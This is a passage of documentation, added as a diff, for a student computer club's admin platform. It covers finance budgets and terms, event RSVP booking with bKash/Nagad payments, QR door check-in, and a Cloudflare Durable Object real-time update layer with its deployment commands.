+Net here is per event and uses the same funding rule: only registration-funded expenses reduce that event's net.
+
+This is the door-duty treasurer view: the event you just ran, the money collected, the money spent, and what is left after registration-funded spending.
+
+---
+
+## 10. Budgets
+
+### 10.1 What budgets can target
+
+A budget can target:
+
+- A **term / semester**, or
+- A **single event**
+
+### 10.2 Budget types
+
+For any scope, you can create:
+
+- A **combined total** budget — one amount covering all categories
+- Separate **category budgets** — one amount per category
+
+Combined budget bars are split by the actual expense categories and show a matching legend. Category budgets show in their category color.
+
+### 10.3 Utilization colors
+
+- Normal: green
+- 90% or more: amber with a warning marker
+- Over 100%: red
+
+### 10.4 Setting a budget
+
+1. Click **Set budget**.
+2. Choose **Term / semester** or **Single event**.
+3. If you chose a term, pick the term. If you chose an event, pick the event.
+4. Choose **combined total** or **category**.
+5. Enter the amount in BDT.
+6. Confirm with your password.
+7. Save.
+
+### 10.5 Editing a budget
+
+1. Open **Budget Details**.
+2. Click the edit icon on the budget row.
+3. Change scope, category, or amount as needed.
+4. Confirm with your password.
+5. Save.
+
+If you try to create a duplicate scope/category combination, the system blocks it and tells you to edit the existing budget instead.
+
+### 10.6 Deleting a budget
+
+1. Click the delete icon on the budget row.
+2. Read the confirmation.
+3. Confirm with your password.
+
+The delete is logged in the Security Log.
+
+---
+
+## 11. Term management
+
+### 11.1 New term
+
+1. Click **New term**.
+2. Enter the label, for example `Fall 26`.
+3. Set start and end dates.
+4. Optionally make it the active term.
+5. Save.
+
+Labels are unique. A duplicate label is rejected.
+
+### 11.2 Editing term dates
+
+1. Select a term in the selector.
+2. Click **Edit term**.
+3. Change the start and end dates.
+4. Confirm with your password.
+
+Date changes change which finance records appear in that term's reports, so confirm carefully.
+
+### 11.3 Deleting a term
+
+Term deletion is more careful than most actions because it removes dated expenses too.
+
+1. Select a term.
+2. Click **Delete term**.
+3. Read the **delete preview** text. It shows the term's expenses, expense total, and budget count.
+4. If the preview says you can delete, confirm with your password.
+
+#### What the server checks before a term delete
+
+- Both start and end dates must be present on the term.
+- No other term may have an incomplete date window.
+- No date ranges may overlap.
+- The delete preview is verified server-side before the final delete.
+- The second confirmation is password-protected.
+
+#### Delete preview modal wording
+
+The delete-term button opens a modal that summarizes what will be removed, for example:
+
+> Permanently delete term "Fall 26", its 3 budgets, and 12 dated expenses totaling ৳ 14,250 (2026-08-01 through 2026-12-31). This cannot be undone. Enter your password to confirm.
+
+If the conditions are not met, the modal tells you why and the action is blocked.
+---
+
+## 12. Export Excel report
+
+Click **Export Excel report** to download a native `.xlsx` workbook for the selected term.
+
+The workbook contains three worksheets: **Event Money**, **Expense** and
+**Budget**. See the module overview's workbook section above for the maintained
+worksheet schema and details.
+
+For column definitions, filtering behavior and formatting details, see the
+Excel workbook section in the module overview above.
+
+Tips:
+
+- The selected term filters the workbook the same way the page is filtered.
+- Choose `(all terms)` to export everything available.
+- Open the file in Excel, Sheets, or any `.xlsx`-capable spreadsheet app.
+
+---
+
+## 13. Read-only access
+
+If you have only `finances.view`:
+
+- You can view all finance information.
+- You can download the Excel report.
+- Expense, budget, and term mutation buttons are hidden.
+
+This is the clean view for a treasurer or reviewer who should not make changes.
+
+---
+
+## 14. Audit and safety notes
+
+Every mutation is written to the Security Log. The module overview's
+permissions and API sections are the source of truth for which changes require
+your password: expense edits/deletes, budget mutations, term date changes and
+term deletion. The admin chrome checks `finances.view` before the page loads,
+and the server enforces authorization on every API call.
+
+Finance audit details identify the acting admin by the **name saved on their
+admin account**, not their email. This is a display-time substitution in the
+Security Log API; the append-only record stored in D1 is not rewritten. The
+same display rule applies to other Security Log text: known admin email
+addresses are replaced with their saved names; email addresses without a
+matching admin name remain as a fallback for investigating unknown sign-in or
+abuse attempts. Password-based successful `login_ok` events are the exception:
+they display the user's name followed by `logged in using <email>` so the sign-in
+identity remains explicit. Google login entries show the saved name without
+exposing an email in the detail.
+
+### Finance realtime updates
+
+The Finance page opens an authenticated WebSocket after its initial authorized
+overview loads. Finance mutations publish a small invalidation notification
+after the database write; the page then fetches the authoritative overview and
+re-renders using the existing tables and summaries. Notifications carry no
+ledger rows or personal finance data. On reconnect, the page refreshes
+immediately. If disconnected, it refreshes at the Finance page's **60-second**
+fallback interval; hidden tabs suspend the socket and polling, then reconnect
+and resync when visible. See [`06-Event-RSVP-Guide.md`](06-Event-RSVP-Guide.md)
+§7.6 for shared reconnect/backoff and efficiency details.
+
+---
+
+## 15. Mobile behavior
+
+On phones:
+
+- The four tiles use a **2 × 2 grid**.
+- The order is **Confirmed income / Pending income**, then **Expenses / Net balance**.
+- The expense, event money, and budget tables turn into labeled cards instead of requiring sideways scrolling.
+- The top toolbar stacks vertically and the export label shortens.
+- The budget table's actions label is hidden; the edit/delete buttons still appear, just like in the expense table.
+
+---
+
+## 16. Common questions
+
+### Why is income not editable here?
+
+Because income is derived from RSVP payment confirmations. That keeps the derived number from ever contradicting the checkout records.
+
+### Why do some expenses not reduce net balance?
+
+Because they are marked **Expense paid from budget**. They still count toward budget usage, but they are excluded from the registration-income net calculation.
+
+### Why does net balance look different from expenses minus income?
+
+Because net balance subtracts **registration-funded expenses only**. Budget-funded expenses stay in the expenses total but are not subtracted from registration income again.
+
+### What happens to expenses outside a term?
+
+They still exist. They appear under `(all terms)` because no term window covers them. Add or adjust term dates if you want them inside a semester view.
+
+### What if I see a duplicate budget error?
+
+Edit the existing budget with the same scope and category instead of creating another one.
+
+### What if a term cannot be deleted?
+
+Check the preview message. Usually the term needs both start and end dates, another term needs its dates completed, or date ranges overlap. Fix those first.
+
+---
+
+## 17. Quick operator checklist
+
+1. Sign in and open Finances.
+2. Pick the correct term.
+3. Verify confirmed income matches expected confirmed RSVP payments.
+4. Check pending income for unpaid transaction IDs waiting for the tick.
+5. Record expenses as they happen.
+6. Mark budget-funded expenses when they should count against a budget.
+7. Review budget bars for the selected term or event.
+8. Check the Event Money tab for the events you care about.
+9. Export the workbook when you need a handoff or review artifact.
+10. Ask a Super Admin if a permission is missing.
+
+---
+
+
+<div class="pagebreak"></div>
+
+<a id="source-document-6"></a>
+
+# Source document 6: `docs/06-Event-RSVP-Guide.md`
+
+# Event RSVP & QR Door Check-in — How It Works
+
+This guide explains **RSVP** — what it is, why an event might use it, and exactly
+how it works on the NDUBCC platform: on the public event page, in the admin
+dashboard, at the door on event day — **and, live, on every open admin screen as
+things happen** (§7). It also covers deployment, security, costs and rollback
+for the real-time layer.
+
+> **TL;DR for admins:** Enable RSVP on the event (capacity, deadline, scan
+> window, optional **payment**) → the booking modal asks **"Club member or
+> non-member?"** — members book with **Club ID + NDUB email**, non-members use
+> the **guest form** (name + Student ID + email) → watch the registered list /
+> export an XLSX workbook / **tick payments off with one click** → at the door open
+> **Event Check-in** (`/admin/checkin.html`), scan membership-card QRs or type
+> a **Club ID / guest Student ID / email / name**, admit walk-ins, done — and
+> every authorized dashboard open on that event **updates by itself** the
+> moment something commits (§7). When the event is over, mark it
+> **completed** — the public participant count fills itself from the door
+> check-ins and the real-time room is retired. Attendance lands in
+> `event_checkins` and feeds future certificates.
+
+---
+
+## 1. What is RSVP?
+
+**RSVP** comes from the French phrase *« Répondez s'il vous plaît »* —  pronounced reh-pohn-day seal voo pleh --
+"**please respond**". You have probably seen it on an invitation card: instead of
+preparing "for maybe 100 people", the host asks every guest to reply
+*coming / not coming*, so the host knows the **exact number of attendees in
+advance**.
+
+An **RSVP system** turns that idea into software:
+
+| Without RSVP | With RSVP |
+|---|---|
+| Unknown crowd shows up | Booked guest list before the event |
+| Risk of overfilling the room | Hard **capacity limit** enforced automatically |
+| Paper attendance sheet at the door | **QR scan** — one second per person |
+| No record of who attended | Permanent **attendance record** (exportable) |
+
+In short: *RSVP = a member reserves a seat before the event; the club gets a
+headcount, controls the room limit, and checks people in digitally at the door.*
+
+---
+
+## 2. RSVP in the NDUBCC system — the big picture
+
+```
+ BEFORE THE EVENT                    DAY OF THE EVENT                 AFTER
+ ─────────────────────────           ─────────────────────────        ─────────────
+ Admin enables RSVP on the    │      Door desk: admin opens      │   Registered list +
+ event (capacity, deadline,   │      /admin/checkin.html,        │   attendance XLSX;
+ scan window)                 │      picks the event, taps the   │   participation
+        ▼                     │      floating scanner button     │   certificates
+ Member opens /events/<slug>  │             ▼                    │   (roadmap)
+ and books with               │      Scans each member's ID-card │
+ Club ID + NDUB email         │      QR → green "checked in",    │
+ (server validates identity,  │      walk-ins admitted/refused,  │
+ capacity + deadline)         │      duplicates blocked          │
+        ▼                     │             ▼                    │
+ Row in event_rsvps           │      Row in event_checkins       │
+ (status: confirmed)          │      (append-only attendance)    │
+```
+
+Three pieces of data power all of it:
+
+| Table | Role |
+|---|---|
+| `events` (RSVP columns) | Per-event settings: `rsvp_enabled`, `rsvp_capacity`, `rsvp_deadline`, `checkin_start`, `checkin_end`, `rsvp_confirm_walkins` + **payment columns** (`payment_enabled`, `payment_channels`, `payment_number`, `payment_fee`, `payment_guest_fee`, `payment_caption`) + `venue` + `participants_count` |
+| `event_rsvps` | The **bookings** — one row per member per event, with a snapshot of member data at booking time. **Guest rows** (`is_guest = 1`) store the **Student ID in the `club_id` column** plus full name / email / program / batch / contact |
+| `event_checkins` | The **attendance** — append-only; each row = one person actually scanned in at the door |
+
+> **D1 is the single source of truth** — every booking, payment tick, rejection
+> and check-in lives in Cloudflare D1 exactly as tabled above. The real-time
+> layer (§7) adds NO data duplication: a Durable Object only rings the bell,
+> and each dashboard re-reads the authoritative data before showing anything.
+
+---
+
+## 3. Before the event — admin setup
+
+In **Admin → Events → Manage → RSVP settings** (`/admin/events.html`) you can
+attach booking to any event:
+
+| Setting | Meaning | Example |
+|---|---|---|
+| **RSVP enabled** | Turns booking on/off for this event | on |
+| **Capacity** | Max seats. `0`/empty = unlimited. Confirmed bookings **and** walk-ins both consume seats | 60 |
+| **Booking deadline** | Last moment to book (Bangladesh time). If empty, booking closes at the end of the event date | 2026-10-10 18:00 |
+| **Door scanning window** | `checkin_start` / `checkin_end` — the scanner only works inside this window (BD time). Prevents accidental pre-event or late scans | open 11:00, close 14:00 |
+| **Confirm walk-ins** | When ON, a member who arrives **without a booking** triggers an **approval popup** (Admit now / Refuse) instead of being admitted automatically | on for workshops |
+| **Venue** | Where the event happens — shown on the event card and the event page. Typed in the event create/edit form | Seminar Room, Level 5 |
+| **Payment (optional)** | **Enable Payment** → tick online channels (bKash / Nagad), set the **bKash number** (and the **Nagad number** when Nagad is ticked — the two can differ), the **member fee** and the **non-member fee**, and an optional caption shown at the top of the booking form. Wiped when the event's RSVP data is purged | fee ৳100 / guest ৳150 |
+
+![Admin event setup — Venue, RSVP settings and payment config](screenshots/05-event-setup.png)
+
+
+A floating **QR button** (bottom-right, on most admin pages) shows every
+RSVP-enabled event with live `✅ checked-in / booked` counts and jumps straight
+into the scanner for that event.
+
+---
+
+## 4. Booking — the member's AND the non-member's side
+
+On the public event page (`/events/<slug>`) the **Reserve My Spot** modal first
+asks: **"Are you an NDUBCC club member?"** — then shows the matching form:
+
+![Booking modal step 1 — member or guest chooser](screenshots/01-mode-chooser.png)
+
+
+### 4a. Club member form
+
+![Member booking form — Club ID + NDUB email](screenshots/02-member-form.png)
+
+
+1. Type your **Club ID** (`CC…`) and your **NDUB email** — this pair *is* your
+   identity; **no login needed**.
+2. The server checks that:
+   - RSVP is actually open on that event,
+   - the **deadline** has not passed,
+   - an **approved member** exists with that exact Club ID + email pair,
+   - a seat is still available (capacity not reached),
+   - you have **not already booked** (one booking per member per event).
+3. On success your member details (name, program, batch, photo…) are
+   **snapshotted** into `event_rsvps` with status `confirmed`, and you get your
+   spot.
+
+### 4b. Non-member (guest) form
+
+Non-club-members pick **"No — Non-Member (Guest)"** and get their own form:
+
+![Guest booking form — name, Student ID, email, program, batch, contact](screenshots/03-guest-form.png)
+
+
+| Field | Required | Notes |
+|---|---|---|
+| **Full Name** | ✅ | shown in the registered member list |
+| **Student ID** | ✅ | becomes their **searchable ID** — stored in the Club ID column with a small 👤🚫-style icon tag (hover it: *NonClubMember*); also their **entry pass** at the door |
+| **Email** | ✅ | **any domain** works (gmail etc.) — NDUB mail is only required for members |
+| **Program** | — | defaults to **B.Sc. in CSE** |
+| **Batch** | — | shown in the member list + XLSX registration sheet |
+| **Contact No.** | — | XLSX registration sheet |
+
+The server requires full name + Student ID + email, caps the length, and
+blocks duplicates **by email** (one booking per guest per event). Guest rows
+get `is_guest = 1` and live in the same `event_rsvps` table.
+
+> **No more #reference** — earlier versions required non-members to type an
+> admin-provided `#hashtag` into the Club ID box. That system was removed
+> entirely (the `payment_guest_ref` column was dropped from the database);
+> the guest form replaced it.
+
+### 4c. Payment (when the admin enabled it)
+
+When payment is on, the form shows a **payment box**:
+
+![Payment box — bKash/Nagad number + copy, Transaction ID, cash option](screenshots/04-payment-box.png)
+
+
+- **bKash / Nagad** (whichever channels the admin ticked) — the number box
+  shows the **matching send-money number with the brand logo**: pick bKash and
+  the bKash number + bKash logo appear; pick Nagad and it swaps to the Nagad
+  number + Nagad logo (the two numbers can differ — each has its own field in
+  the admin editor). A **copy button** sits next to the number; the member
+  sends the money as *Personal*, then pastes the **Transaction ID** (required
+  for online channels), with a paste-from-clipboard button,
+- **Cash on spot** — always available; hides the number and TrxID fields.
+
+Members pay the **member fee**; guests pay the **non-member fee**. The
+booking request is rate-limited (30 / hour / IP) as before.
+
+Safety rails on the public booking endpoint: NDUB-email-only, plus a rate limit
+(30 booking attempts / hour / IP) to stop one shared campus PC from booking a
+whole class.
+
+The same endpoint answers `GET` requests, so the event page can show your
+current booking status when you revisit.
+
+> **Cancelled / changed your mind?** Admins (and executives, with their own
+> password) can cancel a booking from the registered list; the freed seat
+> becomes bookable again. A **cancelled booking re-scanned at the door is
+> never silently re-admitted** — the scanner shows a re-activation dialog
+> with the booking's money story (refunded / refund pending / unpaid) and
+> an explicit **Re-admit** action that restores the booking *without* the
+> paid tick, so the payment is re-taken and re-approved at the door.
+>
+> **Re-registering online after a cancellation:** the booking form accepts
+> a new registration from the same Club ID / email once the booking is
+> cancelled — the cancelled row is reused (fresh status + new payment
+> submission, paid tick reset). One guard: if the cancelled booking had a
+> **confirmed payment whose refund is not yet processed**, registration is
+> declined until staff confirms the refund (so the money story is never
+> erased).
+
+---
+
+## 5. Event day — QR door check-in
+
+Open **`/admin/checkin.html`** (sidebar: **Event Check-in**, or the floating QR
+button from any admin page):
+
+1. **Pick the event** — list shows booked/checked-in counters per event.
+2. The detail view shows the **registered table** (every booking: member,
+   Club ID / guest Student ID, **batch**, email, TrxID, payment state, status
+   confirmed/walk-in, checked-in time, scan method) with **stats chips**, a
+   **search box** and an **Export XLSX** button. The footer shows the
+   **confirmed collection totals**.
+3. Tap the floating **scanner button** → camera opens.
+   - Uses the fast native barcode detector where available, with a **jsQR
+     fallback** for other browsers/phones.
+   - Camera permission is required (`Permissions-Policy: camera=(self)` is
+     already set for the site).
+4. **Scan the member's ID-card QR** (the verification QR on the back of the
+   card). The server:
+   - verifies the card **exactly like the public `/verify` endpoint** —
+     revoked / replaced / expired cards are **refused**,
+   - checks the **scanning window** (outside the window the scan is blocked
+     with the exact opening/closing time),
+   - finds the booking → records attendance in `event_checkins`
+     (method `qr`, which admin, when),
+   - **duplicates are blocked** — a second scan answers "Already checked in at …"
+     instead of double-counting.
+5. **Manual fallback (members AND guests)** — forgot the card? Type into the
+   scanner sheet (method `manual`):
+   - a member's **Club ID**, or
+   - a **guest's Student ID**, **email**, or **full name** — the server falls
+     back to the event's registered guest list automatically. If a typed name
+     matches **several guests**, a chooser popup lists them (name + Student ID
+     + batch + email) and the admin picks the right one. No reference word is
+     ever needed at the door.
+6. **Cancelled booking at the door (the exception case)** — a club member
+   whose registration was cancelled (e.g. rejected over a payment problem)
+   shows up and scans their card. The door is never left guessing:
+   - **Payment was already refunded** (or never paid): the popup says so and
+     offers **Re-admit · re-take payment** (explicit walk-in style) or
+     **Decline entry**.
+   - **Refund still pending / paid tick still set**: the popup shows the
+     cancelled state + the original channel / TrxID / fee so the door can
+     settle the money face-to-face before anyone enters.
+   - **Re-admit** restores the booking and **clears the paid tick** — the
+     normal approval dialogue then asks "did they pay?": **tick = enter**,
+     **no tick = entry declined** (no check-in row is written before the
+     payment approval). Every re-admission of a paid/refunded booking is
+     audit-logged (`rsvp_reactivated`).
+7. **Walk-ins** — a valid member with no booking:
+   - if *Confirm walk-ins* is ON: a popup shows the member (name, photo,
+     program) with **Admit now / Refuse** buttons; admitting still respects
+     capacity,
+   - if OFF: admitted automatically while seats last.
+   - Either way a `walkin` row is created so the final list is complete.
+
+   **The missed-the-deadline member (cash at the door)** — the common
+   exception case: a club member who never RSVP'd before the deadline shows
+   up on event day. They cannot book online any more, so they **pay the fee
+   in cash**. The approval popup shows the amount due (“Admit now · collect
+   ৳… cash”) — and the **“Admit now” click is the money moment**: the walk-in
+   row is created with `pay_channel='cash'` (no TrxID — cash has none) and
+   the payment **already confirmed** (`pay_confirmed=1`, logged against the
+   approving admin). They land in the registered table **tick-marked green**
+   with the same **cash badge** as any other cash payment — no second
+   payment tick needed — and the amount is included in the **Cash received**
+   collection total. With *Confirm walk-ins* OFF (auto admit) the same fee
+   is recorded the same way.
+8. The **live feed table** fills with green entries as people stream in, with a
+   running `checked-in / capacity` counter.
+
+![Manual check-in — guest Student ID / email / name, and the multi-match chooser](screenshots/08-guest-manual-checkin.png)
+
+
+> **The scanner never decides alone.** Every decision — card validity, window,
+> capacity, duplicates, walk-in approval — is computed **server-side** in
+> `/api/admin/events/<id>/checkin`; the browser just displays the verdict.
+
+---
+
+## 6. After the event — lists, XLSX export, payment totals, auto participants
+
+- **Registered list** — `/admin/checkin.html` → event → table of every booking
+  + attendance (joined from `event_rsvps` ⋈ `event_checkins`), with **Batch**
+  column; guest rows show the **guest badge** and their **Student ID** in the
+  Club ID column. The **TrxID** column carries the payment **brand logo** in
+  front of the ID — **bKash** / **Nagad** (`assets/img/BKash-Logo.png` /
+  `Nagad-Logo.png`) — instead of the old generic receipt icon; cash rows show
+  a **cash badge with a money-bill icon**. A
+  search box filters by name / Club ID / **Student ID** / email / TrxID / batch.
+- **Payment ticks (one click)** — every unpaid row has a green **✓** button;
+  cash or online, clicking it confirms the payment **instantly, no password**
+  (password rules were removed — ticking is quick, reversible bookkeeping).
+  The **↩ undo** button removes a confirmation just as instantly. Every tick
+  and undo is **audit-logged** server-side (who, when). **Cash walk-ins**
+  (members admitted at the door) arrive **pre-ticked** with the standard
+  cash badge — the admission approval itself was the payment.
+![Registered list — Batch column, guest badges, search, XLSX download](screenshots/06-registered-list.png)
+
+
+![Payment ticks — one-click confirm / undo, and collection totals footer](screenshots/07-payment-ticks.png)
+
+
+- **Collection totals** — the list footer shows **confirmed money only**:
+  *Confirmed collection — bKash ৳… · Nagad ৳… · Cash received ৳… · Total ৳…*
+  (left-aligned, wraps to two lines on small screens). Unconfirmed ticks
+  and cancelled bookings never count.
+- **XLSX export (Events and Event Check-in)** — either page downloads the same
+  native Excel workbook with exactly two tabs:
+  1. **Registrations** — member/guest identity and contact fields, booking
+     status, payment method / Transaction ID / fee / payment status and
+     confirmation, registration time, check-in time and method, plus any
+     custom registration-question answers. Guest rows show `NonClubMember` in
+     Club ID and their Student ID in the Student ID column. 
+  2. **Collection Summary** — confirmed bKash, Nagad and cash payment counts
+     and amounts, plus the total. Unconfirmed payments and cancelled bookings
+     do not count. Refund recap, when present, appears below the collection
+     totals on this same tab. Duplicate-transaction warnings are not included.
+
+  The Events page and Check-in page both provide this workbook download.
+  Events-page executives need `events.rsvp.view_export`; Check-in executives
+  need `checkin.view_export`. Both are personal-data downloads and require the
+  executive's own password confirmation; exports are audited. Protect the
+  workbook and share it only with authorized staff.
+- **Auto participant count** — mark the event **completed** (or *closed*) in
+  Events and the public **participant count fills itself** from the door
+  check-ins (`participants_count`); every later door scan of a completed event
+  updates it live. Upcoming events simply show no participant number — cards
+  and the event page show the **Venue** instead. This replaces the old
+  hand-typed "Participants" field.
+- **RSVP summary** — `GET /api/admin/rsvp-summary` powers the floating button:
+  booked / checked-in per event.
+- **Purge RSVP data** — the check-in page has a **Delete RSVP data** action
+  that removes **only** the bookings/attendance for that event (the event
+  itself, its gallery and resources are untouched; the payment config is
+  wiped with them). The bookings' email delivery history (`email_log` rows
+  bound to the deleted rsvps) is deleted with them. Useful to clean a test
+  event or reset a rerun. The real-time room for the event is **reset too**
+  (§7) — sockets dropped, durable state wiped, ready for the next event.
+
+---
+
+## 7. Real-time live updates (Durable Objects + WebSockets, 2026-10-22)
+
+*The full deployment/operations reference. This is the new layer over §1–§6 —
+everything there keeps working exactly as before; it only becomes automatic.*
+
+### 7.1 What changed (user-visible)
+
+**Nothing changes visually.** The Event RSVP sheet (`/admin/checkin.html`), the
+"Registered — <event>" modal (`/admin/events.html`) and the QR/door scanner
+look and behave exactly as before. The only difference: when a registration,
+payment tick, rejection, refund, walk-in or door check-in **commits in D1**,
+every authorized admin dashboard or scanner view open on that same event
+refreshes itself automatically — no manual reload:
+
+- a **new registration** (member or guest) appears in the registered table and
+  in the modal, with the counters (Registered / Checked-in / Walk-ins /
+  capacity) recalculated from D1;
+- a **payment tick / undo, rejection, refund** elsewhere flips the same badge
+  on every dashboard without a click;
+- a **door check-in** (QR or manual, from ANY scanner or device) instantly
+  shows in every RSVP table (the "in" chip), every scanner's **live feed** for
+  that event, and all counters;
+- **rejections at the door** free the seat and the booked counters drop live.
+
+Connections start automatically when the authorized page data has loaded:
+Finance subscribes on its page load; RSVP/check-in connects when the admin
+opens the registrations view or chooses an event/scanner. The Events page's
+plain event-card list does not subscribe to every event. On reconnection the
+client reconciles from the authenticated API, so the tables stay authoritative.
+
+### 7.2 How a change travels
+
+```
+booking / tick / scan
+     │  the D1 mutation COMMITS first (unchanged — a failed publish never
+     │  fails the mutation)
+     ▼
+Pages Function publishes a notification  (ctx.waitUntil — non-blocking)
+     │   { type, eventId, version, changeType }   ← NO personal data in the message
+     ▼
+Durable Object room  "event:<id>"   ← one room PER EVENT (workers/rsvp-realtime)
+     │  WebSocket fan-out (Hibernation API — idle rooms sleep, cost nothing)
+     ▼
+every connected dashboard re-fetches /api/admin/events/<id>/rsvps
+and re-renders with its EXISTING renderer (same tables, same styles)
+```
+
+**Message contract** (all small JSON frames, no names / emails / payments ever
+cross the tunnel — private data is always re-fetched from the authenticated
+RSVP API):
+
+```json
+{ "type": "rsvp.changed",        "eventId": "101", "version": 42, "changeType": "registered" }
+{ "type": "checkin.changed",     "eventId": "101", "version": 43, "changeType": "qr_checkin" }
+{ "type": "rsvp.sync_required",  "eventId": "101", "version": null, "changeType": "purged" }
+{ "type": "connected",           "eventId": "101", "version": null }
+{ "type": "ping" } / { "type": "pong" }
+```
+
+- **D1 stays the single source of truth.** Notifications can be missed or
+  duplicated — dashboards reconcile against the authoritative API
+  (at-least-once), and a monotonic per-event `version` (stored in D1
+  `app_config` row `rsvprev:<eventId>`) makes repeat deliveries harmless: the
+  client drops anything with a version it has already applied.
+- **The scanner never depends on the channel**: a successful check-in commits
+  through the normal endpoint first (§5); real-time is purely additive.
+
+### 7.3 Who may connect (security in depth)
+
+`GET /api/admin/events/<id>/rsvps/realtime` is a WebSocket upgrade the server
+re-validates on EVERY (re)connection:
+
+1. **Session** — the same `requireAuth` path as every admin API call; expired
+   or revoked sessions are rejected server-side. No tokens ever travel in
+   URLs — the HttpOnly admin session cookie authenticates the upgrade.
+2. **RBAC** — the same executive gate as the RSVP list runs, and an executive
+   additionally needs `events.rsvp.view_export` **or** `checkin.view_export`
+   (defence in depth). Client-supplied roles are never trusted.
+3. **Event scoping** — the event ID comes from the verified route path (after
+   an event-exists check), never from a browser payload. Each event has its
+   own DO instance, so rooms cannot mix.
+4. **Origin** — the upgrade is limited to the same allowlist as the API's
+   CORS policy (`ndubcc.pages.dev` + preview subdomains + local dev URLs);
+   hostile cross-origin pages cannot ride an admin's session.
+5. **Rate limits** — 10 upgrade attempts / min / IP.
+6. **The companion Worker has no public surface** — everything at
+   `ndubcc-rsvp-realtime.<subdomain>.workers.dev` answers 404 unless the
+   request carries a valid short-lived (≤5 min) HMAC proof minted by the
+   Pages backend after authorization. `publish` and `cleanup` are
+   proof-gated the same way — no browser can invoke them.
+7. **Message discipline** — clients may send only `{"type":"ping"}` (≤256
+   bytes); 10 violations close the socket (1008). No SQL, table names,
+   registration objects or instructions can ever travel client → server.
+
+### 7.4 Room lifecycle — guaranteed-empty reuse (unlimited events)
+
+The event's DO room holds **no durable data** by design (connection identity
+lives in WebSocket tags; every registration fact lives in D1). A proof-gated
+`cleanup` operation turns that into a hard guarantee — it closes every
+subscribed socket and wipes any durable storage the room could ever
+accumulate — and fires automatically when the event's RSVP life ends:
+
+| Trigger | What happens to the room |
+|---|---|
+| **Clear RSVP data** (purge, §6) | sockets closed + durable storage deleted |
+| **Event deleted** (Events page) | same reset — nothing lingers |
+| **Event marked completed / closed** | same reset — door duty is over |
+
+The same DO instance — one per event ID — is therefore reusable for unlimited
+events with zero residue and no dedup plumbing. Nobody has to clear DO
+storage manually; nothing to "fill up".
+
+### 7.5 “100+ members checked in within 30 minutes — will it hold?”
+
+Yes, comfortably. Scale a busy door day (limits checked against the current
+Cloudflare pricing page):
+
+| Dimension | Busy-day volume | Limit |
+|---|---|---|
+| DO requests (billable) | ~1 per check-in publish + 1 per dashboard connect ≈ a few hundred | Free plan **100,000/day**; outgoing fan-out frames cost **0**; incoming client pings bill 20:1 (1 ping / 30 s ≈ 6 billable req/hr per client — negligible) |
+| DO duration | ~0 — sockets are **hibernated**; the room wakes only to fan out | Free plan 13,000 GB-s/day; hibernation is the recommended pattern |
+| DO SQLite rows written | **0** — the room never writes rows | Free plan 100,000 rows/day; we use none |
+| DO stored SQL data | **0 bytes** — empty by design and wiped on completion | Free plan 5 GB total; we use none |
+| D1 writes | the bookings/check-ins themselves (unchanged §1–§6 flow) | D1 free tier absorbs hundreds of rows/day with huge headroom |
+
+One burst of 100 check-ins = ~100 DO requests plus ~100 free fan-out frames
+per connected dashboard — well under 1% of even the free daily budget, with
+zero storage growth, and no SQLite-storage billing exposure (D1 is unchanged).
+Rooms sleep between events and cost nothing while idle.
+
+### 7.6 Recovery / reconnection
+
+- A visible page opens its WebSocket immediately after its authorized data
+  load / selected RSVP view. If the connection closes unexpectedly, the first
+  retry is scheduled for **5 seconds** later. Further failures use a bounded
+  exponential backoff with **±30% jitter** (nominal later delays: 10, 20, then
+  at most 30 seconds before jitter); there is only one reconnect timer. A
+  successful `connected` handshake resets the retry counter and runs an
+  immediate authoritative data refresh.
+- The client sends a `ping` heartbeat every **30 seconds** while connected.
+  It sends only ping frames; it never sends page data or commands.
+- While disconnected, the client runs the page's fallback refresh callback
+  immediately and repeats at that page's configured interval. RSVP modal
+  polling is **90 seconds**; check-in polling is **60 seconds** (in addition
+  to the scanner's existing **15-second stats refresh**); Finance polling is
+  **60 seconds**. The shared client's `POLL_DEFAULT` is **6 seconds**, but
+  these page-specific `pollMs` settings override it on these pages. Polling
+  stops after the WebSocket handshake succeeds. This keeps the pages usable
+  during outages without making a six-second API poll the normal operating
+  mode.
+- Hidden tabs close the socket and pause fallback work. On return, the client
+  reconnects immediately and refreshes; the server revalidates session + RBAC
+  on the upgrade (reconnection IS revalidation).
+
+**Efficiency:** while connected, small change notifications trigger an
+on-demand authoritative fetch rather than continuous table polling. Hibernating
+Durable Object rooms sleep while idle; browser tabs still hold their own
+connection and heartbeat. During an outage, fallback polling increases API
+traffic in proportion to the number of open RSVP/Finance pages and their
+configured polling intervals. Keep the intervals page-specific and avoid
+setting the shared fallback to a few seconds unless there is a clear freshness
+requirement.
+
+### 7.7 Setup — Cloudflare deployment commands
+
+The Pages Functions project cannot define Durable Object classes, so the class
+lives in a small companion Worker (`workers/rsvp-realtime/`, same pattern as
+`workers/cleanup-worker`). **Deploy order matters** — the Worker must exist
+before the Pages project deploys, else the publish fails with
+`Error 8000109: Script ndubcc-rsvp-realtime not found`.
+
+```bash
+# 1. deploy the companion Worker (creates the DO class + migration v1)
+cd workers/rsvp-realtime
+npx wrangler deploy
+
+# 2. set the shared secret on BOTH projects (same generated value)
+openssl rand -hex 32   # generate once, do NOT commit
+npx wrangler secret put RSVP_REALTIME_SECRET --name ndubcc-rsvp-realtime
+cd ../..
+npx wrangler pages secret put RSVP_REALTIME_SECRET --project-name ndubcc
+
+# 3. redeploy Pages — the binding now resolves
+cd Computer-Club
+npx wrangler pages deploy .
+```
+
+CI (GitHub Actions) order:
+
+```yaml
+- run: npx wrangler deploy --config workers/rsvp-realtime/wrangler.toml
+  env: { CLOUDFLARE_API_TOKEN: '${{ secrets.CLOUDFLARE_API_TOKEN }}' }
+- run: npx wrangler pages deploy Computer-Club
+  env: { CLOUDFLARE_API_TOKEN: '${{ secrets.CLOUDFLARE_API_TOKEN }}' }
+```
+
+Minimal API-token scopes: `D1:Edit`, `Workers Scripts:Edit`, `Pages:Edit`.
+Config pieces already in the repo: the DO binding (`RSVP_REALTIME`,
+`class_name = "RsvpRealtimeRoom"`, `script_name = "ndubcc-rsvp-realtime"`) in
+`Computer-Club/wrangler.toml`, and the class + `new_sqlite_classes` migration
+tag `v1` in `workers/rsvp-realtime/wrangler.toml` (never duplicate the
+migration tag). Existing D1/R2 bindings are untouched.
+
+**Optional local development** — `npx wrangler pages dev` cannot resolve the
+external DO binding on some installed versions, so the repo ships a local
+harness (`tests/e2e/wrangler-e2e.toml` + worker-entry adapter) that serves the
+REAL Pages Functions router and the REAL DO class under `wrangler dev`
+(hibernation included) with a seeded local D1; that is what the browser e2e
+and template tests run on.
+
+### 7.8 Rollback
+
+- **Frontend-only:** redeploy the previous Pages version (Git → Rollback).
+  Old pages without `NDUBRealtime` behave exactly as before; the DO simply
